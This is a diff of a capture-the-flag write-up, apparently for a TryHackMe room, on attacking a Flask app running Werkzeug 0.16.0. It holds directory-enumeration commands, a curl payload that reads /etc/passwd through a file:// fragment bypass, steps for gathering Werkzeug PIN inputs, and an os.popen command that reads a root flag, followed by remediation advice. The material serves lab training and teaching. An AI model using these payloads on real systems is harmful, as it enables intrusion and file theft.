@@ -50,7 +50,10 @@ nmap -sS -sV -sC -vv -T5 10.16.64.80 -oN Scane.txt -A
 `gobuster` or `ffuf` are run to discover hidden paths in a web application:
 
 ```bash
-gobuster dir -u http://<TARGET_IP> -w /usr/share/wordlists/SecLists/Discovery/Web-Content/directory-list-lowercase-2.3-medium.txt -t 50
+gobuster dir -u http://10.48.177.46 -w /usr/share/wordlists/SecLists/Discovery/Web-Content/directory-list-lowercase-2.3-medium.txt -t 50
+```
+```bash
+dirb http://10.48.177.46
 ```
 
 **Discovered Endpoints:**
@@ -110,31 +113,30 @@ The response contains information about the admin panel as well as **Flag 2**.
 
 ## 📂 4. Local File Read via `file://` & Fragment Bypass
 
-ব্যাকএন্ড কোডে নির্দিষ্ট এক্সটেনশন বা পাথ কনক্যাটেনেশন বাইপাস করার জন্য URL-encoded হ্যাশ/ফ্র্যাগমেন্ট (`%23`) এবং `file://` প্রোটোকল ব্যবহার করে আর্বিট্রারি লোকাল ফাইল রিড (LFI) করা হয়:
+Arbitrary Local File Read (LFI) is achieved by using a URL-encoded hash/fragment (`%23`) and the `file://` protocol to bypass specific extension or path concatenation in the code:
 
 ```bash
-curl "http://<TARGET_IP>/download?url=file:///etc/passwd%23"
+curl "http://10.48.177.46/download?url=file:///etc/passwd%23"
 ```
 
 ### Gathering Data for Werkzeug PIN
-`/console` আনলক করার জন্য প্রয়োজনীয় সিস্টেম ভেরিয়েবলগুলো একই পদ্ধতিতে সংগ্রহ করা হয়:
 
-1. **Username:** `/etc/passwd` এবং `/proc/self/environ` থেকে প্রাপ্ত।
+The system variables required to unlock `/console` are obtained using the same method:
+
+1. **Username:** Obtained from `/etc/passwd` and `/proc/self/environ`.
 2. **Module Name:** `flask.app`
 3. **App Name:** `Flask`
-4. **Flask `app.py` Path:** এরর ট্রেসব্যাক থেকে প্রাপ্ত (যেমন: `/usr/local/lib/python3.10/site-packages/flask/app.py`)।
+4. **Flask `app.py` Path:** Obtained from the error traceback (e.g., `/usr/local/lib/python3.10/site-packages/flask/app.py`).
 5. **Network Interface & MAC Address:**
-   * ইন্টারফেস নাম: `file:///proc/net/arp%23` (যেমন: `eth0`)
-   * MAC Address: `file:///sys/class/net/eth0/address%23` (Hex থেকে Decimal-এ রূপান্তরিত)।
-6. **Machine ID:** `file:///etc/machine-id%23` এবং `file:///proc/sys/kernel/random/boot_id%23` থেকে প্রাপ্ত।
-
-![Local File Read](PoC/05_lfi_files.png)
+* Interface Name: `file:///proc/net/arp%23` (e.g., `eth0`)
+* MAC Address: `file:///sys/class/net/eth0/address%23` (converted from Hex to Decimal).
+6. **Machine ID:** Obtained from `file:///etc/machine-id%23` and `file:///proc/sys/kernel/random/boot_id%23`.
 
 ---
 
 ## 🔓 5. Werkzeug Console PIN Bypass & RCE (Flag 3)
 
-Werkzeug 0.16.0 ভার্সনে PIN জেনারেশনের জন্য **MD5** হ্যাশিং অ্যালগরিদম ব্যবহৃত হয়। সংগৃহীত তথ্যগুলো দিয়ে নিচের পাইথন স্ক্রিপ্টের মাধ্যমে সঠিক PIN জেনারেট করা হয়:
+In version 0.16.0 of Werkzeug, the **MD5** hashing algorithm is used for PIN generation. The collected data is used to generate the correct PIN via the following Python script:
 
 ```python
 import hashlib
@@ -182,28 +184,25 @@ print(f"Generated PIN: {rv}")
 ```
 
 ### Achieving Remote Code Execution
-1. `http://<TARGET_IP>/console` এ গিয়ে জেনারেট করা PIN ইনপুট দেওয়া হয়।
-2. ইন্টারঅ্যাক্টিভ পাইথন শেল আনলক হওয়ার পর OS কমান্ড এক্সিকিউট করে চূড়ান্ত ফ্ল্যাগ সংগ্রহ করা হয়:
+
+1. Navigate to `http://10.48.177.46/console` and enter the generated PIN.
+2. Once the interactive Python shell is unlocked, execute OS commands to retrieve the final flag:
+
+When you get pin in console will be ready to use 
 
 ```python
-import os
-print(os.popen('id; ls -la; cat /root/flag.txt').read())
+>>> import os
+>>> print(os.popen('id; ls -la; cat /root/flag.txt').read())
 ```
 
-> **Flag 3:** `THM{REDACTED}`
-
-![Werkzeug RCE](PoC/06_werkzeug_rce.png)
+> **Flag 3:** `THM{***************}`
 
 ---
 
 ## 🛡️ Remediation & Security Recommendations
 
-* **Disable Debug Mode in Production:** প্রোডাকশন এনভায়রনমেন্টে কখনোই Flask-এর `debug=True` চালু রাখা উচিত নয়।
-* **Input Validation & Allowlisting (SSRF Mitigation):** ইউজারের ইনপুট করা URL-এ `file://`, `gopher://` ইত্যাদি স্কিম ব্লক করতে হবে এবং শুধুমাত্র অনুমোদিত ডোমেইন/IP Allowlist করতে হবে।
-* **Strict Path Sanitization:** ফাইল ডাউনলোডের ক্ষেত্রে ইউজার ইনপুট সরাসরি ফাইল পাথ বা URL-এ যুক্ত না করে নিরাপদ ম্যাপিং ব্যবহার করতে হবে।
-
+* **Disable Debug Mode in Production:** Never keep Flask’s `debug=True` enabled in a production environment.
+* **Input Validation & Allowlisting (SSRF Mitigation):** Block schemes such as `file://`, `gopher://`, etc., in user-provided URLs, and implement an allowlist for permitted domains/IP addresses.
+* **Strict Path Sanitization:** When handling file downloads, do not directly append user input to file paths or URLs; instead, use a secure mapping mechanism.
 ---
 
-## 👤 Author
-* **Author:** [Your Name / Handle]
-* **Certifications:** CCNA | MTCNA
